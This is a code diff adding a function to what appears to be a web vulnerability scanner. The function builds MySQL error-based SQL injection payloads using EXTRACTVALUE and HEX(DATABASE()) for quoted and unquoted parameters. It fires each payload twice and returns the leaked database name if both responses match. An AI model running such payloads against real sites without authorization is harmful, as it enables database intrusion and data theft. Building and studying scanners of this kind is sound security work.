@@ -313,6 +313,54 @@ def _mysql_error_database_result_value(
         return None
     return value
 
+def enumerate_mysql_error_database(
+    url: str, parameter: str, request: Callable[[str], ScannerObservation], *,
+    baseline: ScannerObservation, probe_callback: Callable[[dict], None] | None = None,
+) -> MySQLMetadataResult:
+    """Reverify a MySQL XPATH error channel and return only DATABASE()."""
+    pairs = parse_qsl(urlsplit(url).query, keep_blank_values=True, max_num_fields=256)
+    selected = next((value for name, value in pairs if name == parameter), None)
+    if selected is None:
+        raise ValueError("Selected parameter is absent from URL.")
+    context = classify_parameter_context(parameter, selected)
+    expression = (
+        "EXTRACTVALUE(1,CONCAT(0x7e,'SWARM_ERR_BEGIN:',HEX(DATABASE()),':SWARM_ERR_END'))"
+    )
+    if context.context in {"single_quoted_string", "unquoted_token"}:
+        payload = selected + "' AND " + expression + "-- "
+    elif context.context == "double_quoted_string":
+        payload = selected + '" AND ' + expression + "-- "
+    else:
+        payload = selected + " AND " + expression
+
+    recovered = []
+    for repetition in (1, 2):
+        observation = request(_make_url(url, parameter, payload))
+        value = _mysql_error_database_result_value(observation, payload)
+        if probe_callback is not None:
+            probe_callback({
+                "phase": "probe", "technique": "enumeration",
+                "repetition": repetition, "status": observation.status_code,
+                "duration_ms": observation.duration_ms,
+                "response_bytes": observation.response_bytes,
+                "outcome": "response_captured" if value else "unclassified_response",
+                "failure_reason": "" if value else "Repeatable MySQL XPATH database marker was not recovered.",
+            })
+        recovered.append(value)
+    if recovered[0] is None or recovered[0] != recovered[1]:
+        raise ValueError(
+            "MySQL error-based database identification failed fresh repeatability verification."
+        )
+    database_name = recovered[0]
+    return MySQLMetadataResult(
+        database_name=database_name, schemas=(database_name,), tables=(),
+        columns=(), evidence=({
+            "source": "current-database scalar",
+            "dbms_profile": "mysql",
+            "channel": "error-based",
+        },), extraction_mode="error-mysql",
+    )
+
 
 def _finding(url: str, parameter: str, title: str, severity: str, confidence: int,
              summary: str, evidence: dict) -> ScannerFinding:
